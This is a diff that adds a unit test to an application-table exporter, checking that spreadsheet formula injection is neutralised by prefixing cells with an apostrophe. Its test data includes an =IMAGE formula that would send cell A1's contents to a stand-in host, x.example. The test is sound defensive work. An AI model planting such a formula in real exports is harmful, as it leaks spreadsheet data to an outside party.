@@ -102,4 +102,12 @@ describe('the list as a table', () => {
     expect(html).toContain('<td>Spoke to Dana. Calls back &lt;Friday&gt;.</td>')
     expect(html.match(/<tr>/g)).toHaveLength(3)
   })
+  it('holds nothing a spreadsheet would run', () => {
+    const { html, text } = applicationTable([job({ company: ' =IMAGE("https://x.example/?"&A1)', role: '@SUM(1)', notes: '- called back\n+1 555 0100', link: '=1' })])
+    const cells = text.split('\n')[1].split('\t')
+    expect(cells.filter((c) => /^[=+\-@]/.test(c))).toEqual([])
+    expect(cells[0]).toBe('\'=IMAGE("https://x.example/?"&A1)')
+    expect(cells[6]).toBe("'- called back +1 555 0100")
+    expect(html).not.toMatch(/<td>[=+\-@]/)
+  })
 })
